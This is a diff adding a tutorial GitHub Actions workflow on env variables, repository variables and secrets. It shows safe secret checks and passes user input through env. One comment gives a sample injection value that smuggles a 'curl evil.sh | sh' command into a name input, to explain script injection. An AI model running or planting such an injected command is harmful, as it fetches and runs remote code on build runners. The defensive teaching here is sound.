@@ -1,0 +1,58 @@
+# ═══════════════════════════════════════════════════════════════════════════
+#  LESSON 06 · Variables, secrets, and staying safe
+#
+#  env:      plain config, visible in logs         (e.g. APP_NAME)
+#  vars.*    repo-level config: Settings → Secrets and variables → Variables
+#  secrets.* passwords/API keys: Settings → Secrets and variables → Secrets
+#            GitHub hides them in logs as ***. Never echo them anyway.
+# ═══════════════════════════════════════════════════════════════════════════
+
+name: "06 · Env & secrets"
+
+on:
+  workflow_dispatch:
+    inputs:
+      name:
+        description: "Your name"
+        default: "Techyzncode learner"
+
+# env at the top = available to every job and step.
+env:
+  APP_NAME: techyzncode-demo
+
+jobs:
+  config:
+    runs-on: ubuntu-latest
+    env:
+      STAGE: staging                # job-level: every step in this job
+    steps:
+      - name: Levels of env
+        env:
+          STEP_ONLY: "only here"    # step-level: just this step
+        run: |
+          echo "APP_NAME  = $APP_NAME"
+          echo "STAGE     = $STAGE"
+          echo "STEP_ONLY = $STEP_ONLY"
+
+      # A step can create env vars for LATER steps by writing to $GITHUB_ENV.
+      - run: echo "BUILD_TIME=$(date -u +%H:%M)" >> "$GITHUB_ENV"
+      - run: echo "Built at $BUILD_TIME UTC"
+
+      - name: Using a secret safely
+        env:
+          API_KEY: ${{ secrets.DEMO_API_KEY }}   # empty if you haven't created it
+        run: |
+          if [ -z "$API_KEY" ]; then
+            echo "No DEMO_API_KEY secret yet. Add one under Settings → Secrets → Actions."
+          else
+            echo "Secret is set (length ${#API_KEY}). Its value is never printed."
+          fi
+
+      # ⚠ SCRIPT INJECTION: ${{ }} is pasted into the script BEFORE bash runs.
+      # If someone types  "; curl evil.sh | sh #  as their name, the unsafe
+      # version would run it. Passing it through env makes it plain text.
+      - name: Greeting (the safe way)
+        env:
+          USER_NAME: ${{ inputs.name }}
+        run: echo "Hello, $USER_NAME!"
+        # ❌ never:  run: echo "Hello, ${{ inputs.name }}!"
